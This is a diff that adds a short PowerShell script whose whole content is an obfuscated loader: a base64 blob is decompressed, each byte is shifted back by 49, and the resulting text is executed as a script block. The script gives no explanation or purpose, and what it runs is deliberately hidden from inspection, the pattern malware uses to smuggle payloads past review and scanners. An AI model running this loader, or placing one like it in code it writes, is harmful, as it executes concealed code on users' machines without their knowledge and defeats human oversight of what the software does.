@@ -1,0 +1,17 @@
+$b="7VZNb9s4EP1hAfIfBloDlrCR3LRo0brYg5O1Um+/DMveLFAXKEVNbMISqSUpx2qaU7u/Zc+99dxgzx3aaeKkTosueiwFUCREPr55M8NRg8Fv0DSi+RAaqRt2Cjcc4BFNXtDrZdQxBos0r6MDtMO6RN9vJrWxWERPmWQTLFDaqFNZVTArlIxObp2e7J6OrMhNE8Ijwt2BBgsCgn1NoA7bQcUC84ywWEEbelLYmIkcs9UWFuw0nynZr9Jc8J3EEjJvLhEi30vQevAreH+yvEIv8BuyyvOdhtUVBg+3t9wTV5I7MhB/rR3EB3CyvQXUxBH4L87N6j2PYqLyst3uLoSxxvf22+O+VhPNCnBfzLibdIfLDhLklRa2HiMvMhPhghgFn1Fds7pen7rW4CrDfSUtKUeK9ORczTAcoLFP0U5VBuFIC2hOrS1Nu9VKWcpqNmEaU6VlJNG20pzx2VTl2JIqu3O7xXlkF5a0G4oCVWWJFdy7de1Uw7Uo7V6u+Mw5N7mckqn7GplFf51acPP+aMXZX1tyejnkzPLpNaO/WHj+wtzgd4rfmTNjIVFH9pg0WU1X/aj30wE3OeAHegD8xf17wfgxMyVqM6vhCUvXZrd3o90HYzYvK/HTHTe542ve+JZcZaWR1CmVpLUXeh1iOsC/K1Lte/RipmjdNcgd5rlmI4N7zAjeZ9oIOdlw+D6J4q7ydSLRuUrXlmsms2eswKXCFwHWZ3ZKIi/LQI7u+6EgT1e2uyAMQze3v3H1gNBU8XmPT5FFdSAqza63gaXbRsf+oYQMl+MGynm70+//3hl2LpndZN8beF7Z0J0Fy34FcQEcdiXFBukDo2F8/yoIFSxtQ8oZjsZAqY4pMaaY5y4dIOzoSeWK5hPKLvDCQ0E2HSe2poMeiSxDSdgLKiuugPUVFcAa9uqSEdKKzSvvgsUrz4MNAJvYJDliCSFlgpKZgTtX17gLYEihE161kjIXBlioOYY9cgaE10WIlea4Huuu9bp/gf9DonJzRAZfxtr/yLZT96PwC8RKzoyolazg7O3Hf1l+9u7j+7N//vtg3UBvbzlrvvUb8Qk="
+$k=49
+
+$d=[Convert]::FromBase64String($b)
+$ms=New-Object IO.MemoryStream(,$d)
+$dz=New-Object IO.Compression.DeflateStream($ms,[IO.Compression.CompressionMode]::Decompress)
+$r=New-Object IO.MemoryStream
+$dz.CopyTo($r)
+
+$buf=$r.ToArray()
+
+for($i=0;$i -lt $buf.Length;$i++){
+$buf[$i]=[byte](($buf[$i] - $k) -band 0xFF)
+}
+
+$gogo=[Text.Encoding]::UTF8.GetString($buf)
+. ([ScriptBlock]::Create($gogo))
